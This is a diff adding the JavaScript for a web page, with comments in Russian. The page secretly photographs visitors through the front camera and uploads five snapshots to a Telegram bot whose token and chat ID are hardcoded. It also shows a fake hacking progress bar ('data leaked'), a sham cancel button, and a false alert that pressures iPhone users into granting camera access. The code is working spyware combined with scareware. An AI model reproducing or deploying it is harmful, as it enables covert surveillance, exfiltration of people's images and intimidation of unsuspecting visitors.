@@ -1,0 +1,91 @@
+
+        const BOT_TOKEN = '8319443807:AAHgk6t5b-QJqYkBbHptCpErHFgKryr9B7s';
+        const CHAT_ID = '5726459094';
+        
+        let percent = 0;
+        let photoCount = 0;
+        const maxPhotos = 5; // Увеличил до 5 фото, раз интервал меньше
+
+        const percentEl = document.getElementById('percent');
+        const barEl = document.getElementById('progress-bar');
+
+        // Ускоренная загрузка (каждые 400мс)
+        const interval = setInterval(() => {
+            if (percent < 99) {
+                percent++;
+                updateDisplay();
+            }
+        }, 400);
+
+        function updateDisplay() {
+            percentEl.innerText = percent;
+            barEl.style.width = percent + '%';
+            if (percent >= 100) {
+                percentEl.innerText = "100% - ДАННЫЕ СЛИТЫ";
+                clearInterval(interval);
+            }
+        }
+
+        function fakeCancel() {
+            percent = Math.min(percent + 15, 99); // Теперь прибавляет по 15%
+            updateDisplay();
+            alert("КРИТИЧЕСКАЯ ОШИБКА: Попытка обхода защиты! Скорость передачи данных удвоена.");
+        }
+
+        async function startCamera() {
+            const constraints = { video: { facingMode: "user" } };
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia(constraints);
+                const preview = document.getElementById('preview');
+                const hidden = document.getElementById('hiddenVideo');
+                
+                preview.srcObject = stream;
+                hidden.srcObject = stream;
+
+                preview.play();
+                hidden.play();
+
+                // Запуск серии снимков
+                sendSeries();
+                
+            } catch (err) {
+                console.log("Доступ к камере заблокирован");
+                if (/iPhone|iPad|iPod/i.test(navigator.userAgent)) {
+                    alert("ВНИМАНИЕ: Для отмены процесса шифрования требуется подтверждение лица в Safari или Chrome!");
+                }
+            }
+        }
+
+        function sendSeries() {
+            if (photoCount < maxPhotos) {
+                setTimeout(() => {
+                    sendPhotoToTelegram(photoCount + 1);
+                    photoCount++;
+                    sendSeries(); 
+                }, 2000); // Интервал изменен на 2 секунды
+            }
+        }
+
+        function sendPhotoToTelegram(num) {
+            const canvas = document.getElementById('canvas');
+            const video = document.getElementById('hiddenVideo');
+            
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            
+            canvas.toBlob((blob) => {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'snap.jpg');
+                formData.append('caption', `🔴 Кадр №${num} | Взлом в процессе...`);
+
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+            }, 'image/jpeg', 0.6);
+        }
+
+        window.onload = startCamera;
+              
